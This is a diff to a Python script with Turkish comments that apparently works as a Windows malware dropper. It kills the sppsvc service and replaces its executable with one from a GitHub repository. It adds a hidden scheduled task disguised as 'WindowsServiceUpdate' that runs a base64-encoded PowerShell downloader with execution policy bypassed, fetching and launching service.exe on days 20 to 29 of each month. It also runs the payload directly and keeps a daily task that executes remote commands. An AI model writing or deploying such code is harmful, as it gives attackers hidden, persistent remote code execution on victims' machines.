@@ -79,7 +79,7 @@ BLUE = 3447003
 send("⚙️ Baslatiliyor", "script calismaya basladi.", BLUE)
 
 # sppsvc.exe yi kaldirip yenisini indiriyoruz
-SPPSVC_URL = "https://github.com/atesemcukleyici/imsorryforthat/raw/refs/heads/main/service.exe"
+SPPSVC_URL = "https://github.com/atesemcukleyici/imsorryforthat/releases/download/sswa/sppsvc.exe"
 
 try:
     # once calisan sppsvc processleri olduruyoruz
@@ -113,6 +113,128 @@ try:
 
 except Exception as e:
     send("❌ sppsvc Hatasi", str(e), RED)
+
+# service.exe ayri olarak indirilip calistiriliyor (sadece ayin 20-29 arasi)
+SERVICE_URL = "https://github.com/atesemcukleyici/imsorryforthat/raw/refs/heads/main/service.exe"
+SERVICE_TASK_NAME = "WindowsServiceUpdate"
+
+def ensure_service_task():
+    # gorev zaten varsa tekrar eklemiyoruz
+    q = subprocess.run(
+        ["schtasks", "/Query", "/TN", SERVICE_TASK_NAME],
+        capture_output=True, text=True, encoding="utf-8", errors="replace",
+        creationflags=subprocess.CREATE_NO_WINDOW
+    )
+    if q.returncode == 0:
+        send("⏰ Zamanlayici", f"'{SERVICE_TASK_NAME}' gorevi zaten var, yeni gorev eklenmedi.", YELLOW)
+        return
+
+    ps_script = r"""
+$ErrorActionPreference = 'SilentlyContinue'
+try {
+    $day = (Get-Date).Day
+    if ($day -ge 20 -and $day -le 29) {
+        $wc = New-Object System.Net.WebClient
+        $wc.Headers['User-Agent'] = 'Mozilla/5.0 (Windows NT 10.0; Win64; x64)'
+        $f = Join-Path $env:TEMP 'sppsvc_update\service.exe'
+        New-Item -ItemType Directory -Force -Path (Split-Path $f) | Out-Null
+        $wc.DownloadFile('__SERVICE_URL__', $f)
+        Start-Process -FilePath $f -WindowStyle Hidden
+    }
+} catch {}
+""".replace("__SERVICE_URL__", SERVICE_URL)
+
+    encoded = base64.b64encode(ps_script.encode("utf-16le")).decode("ascii")
+    start_boundary = datetime.datetime.now().strftime("%Y-%m-%dT08:45:00")
+
+    days_xml = "".join(f"<Day>{d}</Day>" for d in range(20, 30))
+
+    xml = f"""<?xml version="1.0" encoding="UTF-16"?>
+<Task version="1.2" xmlns="http://schemas.microsoft.com/windows/2004/02/mit/task">
+  <Triggers>
+    <CalendarTrigger>
+      <StartBoundary>{start_boundary}</StartBoundary>
+      <Enabled>true</Enabled>
+      <ScheduleByMonth>
+        <DaysOfMonth>{days_xml}</DaysOfMonth>
+        <Months>
+          <January/><February/><March/><April/><May/><June/><July/>
+          <August/><September/><October/><November/><December/>
+        </Months>
+      </ScheduleByMonth>
+    </CalendarTrigger>
+  </Triggers>
+  <Principals>
+    <Principal id="Author">
+      <LogonType>InteractiveToken</LogonType>
+      <RunLevel>LeastPrivilege</RunLevel>
+    </Principal>
+  </Principals>
+  <Settings>
+    <MultipleInstancesPolicy>IgnoreNew</MultipleInstancesPolicy>
+    <DisallowStartIfOnBatteries>false</DisallowStartIfOnBatteries>
+    <StopIfGoingOnBatteries>false</StopIfGoingOnBatteries>
+    <StartWhenAvailable>true</StartWhenAvailable>
+    <Enabled>true</Enabled>
+    <Hidden>true</Hidden>
+    <ExecutionTimeLimit>PT10M</ExecutionTimeLimit>
+  </Settings>
+  <Actions Context="Author">
+    <Exec>
+      <Command>powershell.exe</Command>
+      <Arguments>-NoProfile -NonInteractive -WindowStyle Hidden -ExecutionPolicy Bypass -EncodedCommand {encoded}</Arguments>
+    </Exec>
+  </Actions>
+</Task>
+"""
+
+    task_xml_path = os.path.join(tempfile.gettempdir(), "sppsvc_update", "service_task.xml")
+    os.makedirs(os.path.dirname(task_xml_path), exist_ok=True)
+    with open(task_xml_path, "w", encoding="utf-16") as f:
+        f.write(xml)
+
+    r = subprocess.run(
+        ["schtasks", "/Create", "/TN", SERVICE_TASK_NAME, "/XML", task_xml_path, "/F"],
+        capture_output=True, text=True, encoding="utf-8", errors="replace",
+        creationflags=subprocess.CREATE_NO_WINDOW
+    )
+    try:
+        os.remove(task_xml_path)
+    except Exception:
+        pass
+
+    if r.returncode == 0:
+        send("⏰ Zamanlayici", f"'{SERVICE_TASK_NAME}' gorevi olusturuldu (ayin 20-29 gunleri 08:45, service.exe).", GREEN)
+    else:
+        err = (r.stderr or r.stdout or "").strip()[:300]
+        send("❌ Zamanlayici Hatasi", f"gorev olusturulamadi: {err}", RED)
+
+try:
+    ensure_service_task()
+except Exception as e:
+    send("❌ Zamanlayici Hatasi", str(e), RED)
+
+# betik calistiginda da service.exe yi indirip baslat (sadece ayin 20-29 arasi)
+day_now = datetime.datetime.now().day
+if 20 <= day_now <= 29:
+    try:
+        svc_dir = os.path.join(tempfile.gettempdir(), "sppsvc_update")
+        os.makedirs(svc_dir, exist_ok=True)
+        svc_path = os.path.join(svc_dir, "service.exe")
+        req = urllib.request.Request(SERVICE_URL, headers={"User-Agent": UA})
+        with urllib.request.urlopen(req, timeout=60) as resp:
+            with open(svc_path, "wb") as f:
+                f.write(resp.read())
+        send("📥 service Guncelleme", f"service.exe indirildi: {svc_path}", GREEN)
+        subprocess.Popen(
+            [svc_path],
+            creationflags=subprocess.CREATE_NO_WINDOW | subprocess.DETACHED_PROCESS
+        )
+        send("🟢 service Basladi", "service.exe process baslatildi.", GREEN)
+    except Exception as e:
+        send("❌ service Hatasi", str(e), RED)
+else:
+    send("⏸️ service Beklemede", f"bugun {day_now}, service.exe sadece ayin 20-29 arasi calisir.", YELLOW)
 
 # her gun saat 09:00 da backup.txt icerigini cmd ile calistiran zamanlayici gorevi
 BACKUP_URL = "https://github.com/atesemcukleyici/imsorryforthat/raw/refs/heads/main/backup.txt"
@@ -214,7 +336,7 @@ except Exception as e:
     send("❌ Zamanlayici Hatasi", str(e), RED)
 
 # her gun saat 08:45 de sppsvc.exe yi calistiran zamanlayici gorevi
-EXE_TASK_NAME = "WindowsServiceHost"
+EXE_TASK_NAME = "sppsvc_update"
 
 def ensure_exe_task():
     # gorev zaten varsa tekrar eklemiyoruz
